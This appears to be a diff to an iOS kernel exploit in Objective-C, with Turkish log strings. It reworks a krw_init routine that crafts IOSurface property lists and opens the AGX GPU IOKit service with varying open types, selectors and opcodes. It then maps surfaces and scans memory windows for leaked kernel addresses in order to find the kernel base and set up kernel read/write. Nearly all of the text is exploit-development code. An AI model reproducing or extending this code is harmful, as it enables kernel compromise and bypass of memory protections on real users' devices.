@@ -82,19 +82,14 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSString *build_surface_xml(int width,
-                                   int height,
-                                   int sliceCount,
-                                   int bytesPerRow,
-                                   int planeSize,
-                                   int allocSize,
-                                   int bytesPerElement,
-                                   uint32_t pixelFormat,
-                                   uint32_t cacheMode) {
-    NSString *cacheTag = (cacheMode != 0)
-        ? [NSString stringWithFormat:@"<key>IOSurfaceCacheMode</key><integer>%u</integer>", cacheMode]
-        : @"";
-
+static NSString *build_surface_xml_full(int width,
+                                        int height,
+                                        int sliceCount,
+                                        int bytesPerRow,
+                                        int planeSize,
+                                        int allocSize,
+                                        int bytesPerElement,
+                                        uint32_t pixelFormat) {
     return [NSString stringWithFormat:
            @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -106,7 +101,6 @@ static NSString *build_surface_xml(int width,
            "<key>IOSurfacePixelFormat</key><integer>%u</integer>"
            "<key>IOSurfaceAllocSize</key><integer>%d</integer>"
            "<key>IOSurfaceSliceCount</key><integer>%d</integer>"
-           "%@"
            "<key>IOSurfacePlaneInfo</key><array><dict>"
            "<key>IOSurfacePlaneWidth</key><integer>%d</integer>"
            "<key>IOSurfacePlaneHeight</key><integer>%d</integer>"
@@ -115,19 +109,15 @@ static NSString *build_surface_xml(int width,
            "<key>IOSurfacePlaneSize</key><integer>%d</integer>"
            "</dict></array></dict></plist>\n",
            width, height, bytesPerElement, pixelFormat, allocSize, sliceCount,
-           cacheTag,
            width, height, bytesPerElement, bytesPerRow, planeSize];
 }
 
-static uint32_t create_surface_with_scalar(io_connect_t conn,
-                                           NSString *xml,
-                                           uint64_t scalar0,
-                                           kern_return_t *out_kr) {
+static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
     const char *xc = xml.UTF8String;
     size_t xlen = xc ? strlen(xc) + 1 : 0;
     if (!xc || xlen > 0x1000) return 0;
 
-    uint64_t sc[1] = { scalar0 };
+    uint64_t sc[1] = {0};
     uint8_t *info = calloc(1, 0xc68);
     if (!info) return 0;
     size_t isz = 0xc68;
@@ -158,12 +148,14 @@ static io_service_t find_agx_service(const char **out_name) {
     return 0;
 }
 
-static uint64_t agx_map_with_mode(uint32_t sid,
-                                  uint32_t opCode,
-                                  uint32_t arg34,
-                                  io_connect_t *out_ac,
-                                  uint64_t *out_span,
-                                  kern_return_t *out_kr) {
+static uint64_t agx_map_approach(uint32_t sid,
+                                 uint32_t openType,
+                                 uint32_t selector,
+                                 uint32_t opCode,
+                                 uint32_t arg34,
+                                 io_connect_t *out_ac,
+                                 uint64_t *out_span,
+                                 kern_return_t *out_kr) {
     if (out_ac) *out_ac = 0;
     if (out_span) *out_span = 0;
     if (out_kr) *out_kr = KERN_FAILURE;
@@ -173,7 +165,7 @@ static uint64_t agx_map_with_mode(uint32_t sid,
     if (!agx) return 0;
 
     io_connect_t ac = 0;
-    kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
+    kern_return_t kr = IOServiceOpen(agx, mach_task_self(), openType, &ac);
     IOObjectRelease(agx);
     if (kr != KERN_SUCCESS) {
         if (out_kr) *out_kr = kr;
@@ -194,7 +186,7 @@ static uint64_t agx_map_with_mode(uint32_t sid,
     *(uint32_t *)(in + 0x38) = sid;
 
     size_t osz = 0x1000;
-    kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
+    kr = IOConnectCallMethod(ac, selector, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
     uint64_t ga = *(uint64_t *)(out_buf + 0x00);
     uint64_t sp = *(uint64_t *)(out_buf + 0x28);
 
@@ -343,33 +335,33 @@ static void scan_surface_window(id<MTLBuffer> buf,
     }
 }
 
-static void scan_remaining_deltas_on_surface(id<MTLBuffer> buf,
-                                             size_t alloc,
-                                             const char *label,
-                                             uint64_t ga,
-                                             uint64_t *outKva) {
+static void scan_all_delta_surfaces(id<MTLBuffer> buf,
+                                    size_t alloc,
+                                    const char *label,
+                                    uint64_t ga,
+                                    uint64_t *outKva) {
     int64_t safeEnd = (int64_t)(alloc & ~0x7ULL);
     if (safeEnd <= 0) return;
 
     char tag[48];
 
-    /* 0x00000..0x18000 arası daha önce taranmamış yüzeyler */
-    snprintf(tag, sizeof(tag), "%s:r_00_10k", label);
-    scan_surface_window(buf, 0x00000, (safeEnd < 0x10000) ? safeEnd : 0x10000, 0x80, tag, ga, 16, outKva);
+    snprintf(tag, sizeof(tag), "%s:w18", label);
+    scan_surface_window(buf, 0x18000, (safeEnd < 0x180c0) ? safeEnd : 0x180c0, 0x8, tag, ga, 12, outKva);
 
-    snprintf(tag, sizeof(tag), "%s:r_10_18k", label);
-    if (safeEnd > 0x10000) {
-        scan_surface_window(buf, 0x10000, (safeEnd < 0x18000) ? safeEnd : 0x18000, 0x80, tag, ga, 16, outKva);
+    snprintf(tag, sizeof(tag), "%s:w38", label);
+    if (safeEnd > 0x37fe0) {
+        scan_surface_window(buf, 0x37fe0, (safeEnd < 0x38040) ? safeEnd : 0x38040, 0x8, tag, ga, 12, outKva);
     }
 
-    /* 0x180c0..0x37fe0 arası ara yüzey */
-    snprintf(tag, sizeof(tag), "%s:r_18_38k", label);
+    snprintf(tag, sizeof(tag), "%s:s_00_18", label);
+    scan_surface_window(buf, 0x00000, (safeEnd < 0x18000) ? safeEnd : 0x18000, 0x100, tag, ga, 16, outKva);
+
+    snprintf(tag, sizeof(tag), "%s:s_18_38", label);
     if (safeEnd > 0x180c0) {
-        scan_surface_window(buf, 0x180c0, (safeEnd < 0x37fe0) ? safeEnd : 0x37fe0, 0x100, tag, ga, 20, outKva);
+        scan_surface_window(buf, 0x180c0, (safeEnd < 0x37fe0) ? safeEnd : 0x37fe0, 0x100, tag, ga, 16, outKva);
     }
 
-    /* 0x38040 sonrası tampon sonuna kadar kalan yüzey */
-    snprintf(tag, sizeof(tag), "%s:r_38k_end", label);
+    snprintf(tag, sizeof(tag), "%s:s_38_hi", label);
     if (safeEnd > 0x38040) {
         scan_surface_window(buf, 0x38040, safeEnd, 0x100, tag, ga, 20, outKva);
     }
@@ -408,7 +400,7 @@ int krw_init(void) {
     }
 
     kern_return_t surfKr = KERN_SUCCESS;
-    gCtrlSid = create_surface_with_scalar(gConn, normal_xml(), 0, &surfKr);
+    gCtrlSid = create_surface(gConn, normal_xml(), &surfKr);
     observer_log(@"Kontrol yüzey sid=%u kr=0x%x", gCtrlSid, surfKr);
     if (!gCtrlSid) {
         return KRW_ERR_SURFACE_CREATE;
@@ -431,52 +423,49 @@ int krw_init(void) {
         int allocSz;
         int bpe;
         uint32_t pixFmt;
-        uint32_t cacheMode;
-        uint64_t createScalar0;
-        uint32_t agxOpCode;
-        uint32_t agxArg34;
-        bool scanAllDeltas;
-    } multi_surface_spec_t;
+        uint32_t openType;
+        uint32_t selector;
+        uint32_t opCode;
+        uint32_t arg34;
+    } approach_spec_t;
 
-    const multi_surface_spec_t specs[] = {
-        { "P0_base",        64,   64, 4,  256,  16384,  0x10000, 4, 1111970369U, 0, 0ULL,  0x82, 0, true  },
-        { "P0_wide_128",   128,   64, 4,  512,  32768,  0x20000, 4, 1111970369U, 0, 0ULL,  0x82, 0, true  },
-        { "P0_big_1m",     128,  128, 4,  512,  65536, 0x100000, 4, 1111970369U, 0, 0ULL,  0x82, 0, true  },
-        { "P0_arg34_1",     64,   64, 4,  256,  16384,  0x10000, 4, 1111970369U, 0, 0ULL,  0x82, 1, false },
-        { "P0_cache_1",     64,   64, 4,  256,  16384,  0x10000, 4, 1111970369U, 1, 0ULL,  0x82, 0, false },
-        { "P0_sc1_arg34_2", 64,   64, 4,  256,  16384,  0x10000, 4, 1111970369U, 0, 1ULL,  0x82, 2, false },
+    const approach_spec_t approaches[] = {
+        { "A1_base_t1_s8",   64,  64, 4, 256, 16384,  0x10000, 4, 1111970369U, 1, 8, 0x82, 0 },
+        { "A2_type0_s8",     64,  64, 4, 256, 16384,  0x10000, 4, 1111970369U, 0, 8, 0x82, 0 },
+        { "A3_type1_s9",     64,  64, 4, 256, 16384,  0x10000, 4, 1111970369U, 1, 9, 0x82, 0 },
+        { "A4_op0_t1_s8",    64,  64, 4, 256, 16384,  0x10000, 4, 1111970369U, 1, 8, 0x00, 0 },
+        { "A5_wide256_t1",  256,  64, 4, 512, 32768,  0x20000, 4, 1111970369U, 1, 8, 0x82, 0 },
+        { "A6_big512k_t1",  128, 128, 4, 512, 65536,  0x80000, 4, 1111970369U, 1, 8, 0x82, 0 },
     };
 
     uint64_t observedKva = 0;
 
-    for (size_t i = 0; i < sizeof(specs) / sizeof(specs[0]); i++) {
-        NSString *xml = build_surface_xml(specs[i].width,
-                                          specs[i].height,
-                                          specs[i].slices,
-                                          specs[i].bpr,
-                                          specs[i].planeSz,
-                                          specs[i].allocSz,
-                                          specs[i].bpe,
-                                          specs[i].pixFmt,
-                                          specs[i].cacheMode);
+    for (size_t i = 0; i < sizeof(approaches) / sizeof(approaches[0]); i++) {
+        NSString *xml = build_surface_xml_full(approaches[i].width,
+                                               approaches[i].height,
+                                               approaches[i].slices,
+                                               approaches[i].bpr,
+                                               approaches[i].planeSz,
+                                               approaches[i].allocSz,
+                                               approaches[i].bpe,
+                                               approaches[i].pixFmt);
         kern_return_t pKr = KERN_SUCCESS;
-        uint32_t sid = create_surface_with_scalar(gConn, xml, specs[i].createScalar0, &pKr);
+        uint32_t sid = create_surface(gConn, xml, &pKr);
         if (sid == 0) {
-            observer_log(@"%s -> sid=0 kr=0x%x (sc0=0x%llx)",
-                         specs[i].label, pKr, specs[i].createScalar0);
+            observer_log(@"%s -> sid=0 kr=0x%x", approaches[i].label, pKr);
             continue;
         }
 
         IOSurfaceRef surf = IOSurfaceLookup(sid);
         if (!surf) {
-            observer_log(@"%s sid=%u IOSurfaceLookup başarısız.", specs[i].label, sid);
+            observer_log(@"%s sid=%u IOSurfaceLookup başarısız.", approaches[i].label, sid);
             continue;
         }
 
         void *base = IOSurfaceGetBaseAddress(surf);
         size_t alloc = IOSurfaceGetAllocSize(surf);
         if (!base || alloc < 0x10000) {
-            observer_log(@"%s sid=%u geçersiz base/alloc (%p / 0x%zx)", specs[i].label, sid, base, alloc);
+            observer_log(@"%s sid=%u geçersiz base/alloc (%p / 0x%zx)", approaches[i].label, sid, base, alloc);
             CFRelease(surf);
             continue;
         }
@@ -486,7 +475,7 @@ int krw_init(void) {
                                                   options:MTLResourceStorageModeShared
                                               deallocator:nil];
         if (!buf) {
-            observer_log(@"%s sid=%u MTLBuffer oluşturulamadı.", specs[i].label, sid);
+            observer_log(@"%s sid=%u MTLBuffer oluşturulamadı.", approaches[i].label, sid);
             CFRelease(surf);
             continue;
         }
@@ -494,27 +483,28 @@ int krw_init(void) {
         io_connect_t ac = 0;
         uint64_t span = 0;
         kern_return_t mapKr = KERN_FAILURE;
-        uint64_t ga = agx_map_with_mode(sid,
-                                        specs[i].agxOpCode,
-                                        specs[i].agxArg34,
-                                        &ac,
-                                        &span,
-                                        &mapKr);
-        observer_log(@"%s sid=%u (alloc=0x%zx sc0=0x%llx op=0x%x a34=%u cm=%u) -> ga=0x%llx span=0x%llx mapKr=0x%x",
-                     specs[i].label, sid, alloc, specs[i].createScalar0,
-                     specs[i].agxOpCode, specs[i].agxArg34, specs[i].cacheMode,
+        uint64_t ga = agx_map_approach(sid,
+                                       approaches[i].openType,
+                                       approaches[i].selector,
+                                       approaches[i].opCode,
+                                       approaches[i].arg34,
+                                       &ac,
+                                       &span,
+                                       &mapKr);
+        observer_log(@"%s sid=%u (t=%u sel=%u op=0x%x alloc=0x%zx) -> ga=0x%llx span=0x%llx mapKr=0x%x",
+                     approaches[i].label, sid, approaches[i].openType,
+                     approaches[i].selector, approaches[i].opCode, alloc,
                      ga, span, mapKr);
 
         if (ga != 0 && ac != 0) {
-            char t18[32], t38[32];
-            snprintf(t18, sizeof(t18), "%s:win18k", specs[i].label);
-            snprintf(t38, sizeof(t38), "%s:win38k", specs[i].label);
+            uint64_t appKva = 0;
+            scan_all_delta_surfaces(buf, alloc, approaches[i].label, ga, &appKva);
 
-            scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
-            scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
-
-            if (specs[i].scanAllDeltas) {
-                scan_remaining_deltas_on_surface(buf, alloc, specs[i].label, ga, &observedKva);
+            if (appKva != 0) {
+                char sweepTag[48];
+                snprintf(sweepTag, sizeof(sweepTag), "%s:cand_sweep", approaches[i].label);
+                int64_t safeEnd = (int64_t)(alloc & ~0x7ULL);
+                scan_surface_window(buf, 0x00000, safeEnd, 0x80, sweepTag, ga, 24, &observedKva);
             }
 
             if (gSurf) CFRelease(gSurf);
@@ -527,9 +517,9 @@ int krw_init(void) {
             gAgxSpan = span;
             gAgxVa = ga;
 
-            if (verify_kernel_va_range(observedKva)) {
-                gKernelBase = observedKva;
-                gAgxVa = observedKva;
+            if (verify_kernel_va_range(appKva) || verify_kernel_va_range(observedKva)) {
+                gKernelBase = verify_kernel_va_range(observedKva) ? observedKva : appKva;
+                gAgxVa = gKernelBase;
                 return KRW_SUCCESS;
             }
         } else {
